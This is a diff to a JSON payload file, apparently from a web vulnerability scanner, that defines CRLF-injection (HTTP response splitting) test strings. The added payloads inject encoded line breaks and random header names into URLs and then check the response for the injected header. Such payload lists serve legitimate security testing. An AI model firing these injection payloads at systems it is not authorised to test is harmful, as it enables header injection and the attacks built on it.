@@ -1,60 +1,39 @@
 {
     "description": "HTTP Response Splitting (CRLF Injection)",
     "vuln_code": "CRLF",
+    "redirect": false,
     "payloads": [
         {
-            "payload": "foo%0D%0Afoo:foo",
-            "verify": [
-                "foo"
-            ],
-            "type": "header"
-        },
-        {
             "payload": [
-                "http://www.example.com%0ATH[RANDOM_4]:test",
-                "https://www.example.com%0ATH[RANDOM_4]:test",
-                "//www.example.com%0ATH[RANDOM_4]:test",
-                "http://[tested.domain].www.example.com%0ATH[RANDOM_4]:test",
-                "https://[tested.domain].www.example.com%0ATH[RANDOM_4]:test",
-                "//[tested.domain].www.example.com%0ATH[RANDOM_4]:test",
-                "http://www.example.com/[tested.domain]%0ATH[RANDOM_4]:test",
-                "https://www.example.com/[tested.domain]%0ATH[RANDOM_4]:test",
-                "//www.example.com/[tested.domain]%0ATH[RANDOM_4]:test",
-                "http://[tested.domain]@www.example.com%0ATH[RANDOM_4]:test",
-                "https://[tested.domain]@www.example.com%0ATH[RANDOM_4]:test",
-                "//[tested.domain]@www.example.com%0ATH[RANDOM_4]:test",
-                "http://www.example.com%250D%250ATH[RANDOM_4]:test",
-                "https://www.example.com%250D%250ATH[RANDOM_4]:test",
-                "//www.example.com%250D%250ATH[RANDOM_4]:test",
-                "http://[tested.domain].www.example.com%250D%250ATH[RANDOM_4]:test",
-                "https://[tested.domain].www.example.com%250D%250ATH[RANDOM_4]:test",
-                "//[tested.domain].www.example.com%250D%250ATH[RANDOM_4]:test",
-                "http://www.example.com/[tested.domain]%250D%250ATH[RANDOM_4]:test",
-                "https://www.example.com/[tested.domain]%250D%250ATH[RANDOM_4]:test",
-                "//www.example.com/[tested.domain]%250D%250ATH[RANDOM_4]:test",
-                "http://[tested.domain]@www.example.com%250D%250ATH[RANDOM_4]:test",
-                "https://[tested.domain]@www.example.com%250D%250ATH[RANDOM_4]:test",
-                "//[tested.domain]@www.example.com%250D%250ATH[RANDOM_4]:test",
-                "en%0ATH[RANDOM_4]:test",
-                "en%250D%250ATH[RANDOM_4]:test",
-                "http://www.example.com%0D%0ATH[RANDOM_4]:test",
-                "https://www.example.com%0D%0ATH[RANDOM_4]:test",
-                "//www.example.com%0D%0ATH[RANDOM_4]:test",
-                "http://[tested.domain].www.example.com%0D%0ATH[RANDOM_4]:test",
-                "https://[tested.domain].www.example.com%0D%0ATH[RANDOM_4]:test",
-                "//[tested.domain].www.example.com%0D%0ATH[RANDOM_4]:test",
-                "http://www.example.com/[tested.domain]%0D%0ATH[RANDOM_4]:test",
-                "https://www.example.com/[tested.domain]%0D%0ATH[RANDOM_4]:test",
-                "//www.example.com/[tested.domain]%0D%0ATH[RANDOM_4]:test",
-                "http://[tested.domain]@www.example.com%0D%0ATH[RANDOM_4]:test",
-                "https://[tested.domain]@www.example.com%0D%0ATH[RANDOM_4]:test",
-                "//[tested.domain]@www.example.com%0D%0ATH[RANDOM_4]:test",
-                "en%0D%0ATH[RANDOM_4]:test"
+                "http://www.example.com%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "http://www.example.com/%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "https://www.example.com%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "https://www.example.com/%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "//www.example.com%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "//www.example.com/%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "http://www.example.com?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "http://www.example.com/?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "https://www.example.com?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "https://www.example.com/?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "//www.example.com?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "//www.example.com/?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "http://[tested.domain]%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "http://[tested.domain]/%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "https://[tested.domain]%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "https://[tested.domain]/%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "//[tested.domain]%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "//[tested.domain]/%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "http://[tested.domain]?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "http://[tested.domain]/?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "https://[tested.domain]?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "https://[tested.domain]/?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "//[tested.domain]?foo=%0D%0A[RANDOM_10]:[RANDOM_10]",
+                "//[tested.domain]/?foo=%0D%0A[RANDOM_10]:[RANDOM_10]"
             ],
             "verify": [
-                "TH[RANDOM_4]"
+                "[RANDOM_10]:[RANDOM_10]"
             ],
-            "type": "header"
+            "type": "HEADER"
         }
     ]
 }
